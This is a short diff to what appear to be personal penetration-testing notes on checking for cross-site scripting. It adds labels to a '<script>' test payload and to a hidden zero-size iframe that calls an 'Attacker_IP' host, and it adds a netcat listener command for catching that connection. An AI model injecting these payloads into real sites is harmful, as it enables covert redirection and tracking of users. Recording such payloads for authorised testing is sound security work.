@@ -3,5 +3,8 @@
 
 ## Check XSS
 To enter scripts into user inputs
-* `<script>Hi</script>`
-* `<iframe SRC="http://Attacker_IP/report" height = "0" width ="0"></iframe>`
+* Local XSS: `<script>Hi</script>`
+* Browser redirection: `<iframe SRC="http://Attacker_IP/report" height = "0" width ="0"></iframe>`
+
+To listen to remote connection from browser redirection
+* In attacker machine, `nc -nlvp 80`
